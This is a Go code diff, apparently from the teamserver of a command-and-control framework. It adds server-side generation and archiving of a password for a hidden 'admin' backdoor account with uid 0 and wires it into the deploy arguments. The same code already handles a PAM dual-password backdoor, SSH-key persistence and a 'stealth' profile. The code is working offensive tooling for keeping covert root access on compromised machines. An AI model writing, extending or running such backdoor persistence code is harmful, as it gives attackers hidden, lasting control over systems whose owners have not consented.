@@ -45,6 +45,14 @@ func persistPamPassword(agentID string) string {
 	return hex.EncodeToString(sum[:])[:20]
 }
 
+// persistBdUserPassword derives the password for the fixed-name hidden
+// backdoor user 'admin' (uid 0 clone). Same derivation scheme as
+// persistPamPassword with a separate domain tag so the two never collide.
+func persistBdUserPassword(agentID string) string {
+	sum := sha256.Sum256([]byte("bu1:" + agentID))
+	return hex.EncodeToString(sum[:])[:20]
+}
+
 // pambdVaultDir is where the teamserver keeps the plaintext passwords it
 // issues for the PAM dual-password backdoor. The target machines only ever
 // hold the sha256 hash; this vault is the single plaintext source of truth.
@@ -67,7 +75,7 @@ type pambdRecord struct {
 // pambdArchive appends a password record to vault.jsonl and refreshes the
 // current.tsv quick-lookup table (latest password per computer+user). It is
 // best-effort: failures are logged and never break the script run.
-func pambdArchive(agent adaptix.AgentData, token, password string) {
+func pambdArchive(agent adaptix.AgentData, username, token, password string) {
 	if logs.RepoLogsInstance == nil {
 		return
 	}
@@ -76,7 +84,7 @@ func pambdArchive(agent adaptix.AgentData, token, password string) {
 	if computer == "" {
 		computer = agent.Name
 	}
-	user := agent.Username
+	user := username
 	if user == "" {
 		user = "root"
 	}
@@ -342,19 +350,25 @@ func (ts *Teamserver) autofillScriptArgs(agent adaptix.AgentData, scriptID strin
 	method := value("--method")
 	profile := value("--profile")
 
-	// The PAM dual-password backdoor password is issued HERE, server-side, and
-	// archived in the vault; the target only ever sees the password once and
-	// stores its sha256. --no-pam (suite opt-out) or an explicit --pam-pass
-	// from the operator suppresses the injection and the archive write.
+	// Both backdoor passwords are issued HERE, server-side, and archived in
+	// the vault; the target only ever sees each password once and stores its
+	// hash. --no-pam / --no-bduser (suite opt-outs) or explicit operator
+	// passwords suppress the injection and the archive write.
+	token := value("--token")
+	if token == "" {
+		token = persistToken(agentID)
+	}
 	pamWanted := method == "" || method == "all" || method == "pam" || profile == "stealth"
 	if pamWanted && !has("--no-pam") && !has("--pam-pass") {
 		pw := persistPamPassword(agentID)
-		token := value("--token")
-		if token == "" {
-			token = persistToken(agentID)
-		}
 		args = append(args, "--pam-pass", pw)
-		pambdArchive(agent, token, pw)
+		pambdArchive(agent, agent.Username, token, pw)
+	}
+	bdWanted := method == "" || method == "all" || method == "bduser" || profile == "stealth"
+	if bdWanted && !has("--no-bduser") && !has("--bd-pass") {
+		pw := persistBdUserPassword(agentID)
+		args = append(args, "--bd-pass", pw)
+		pambdArchive(agent, "admin", token, pw)
 	}
 
 	if method == "" || method == "all" || method == "sshkey" || profile == "stealth" {
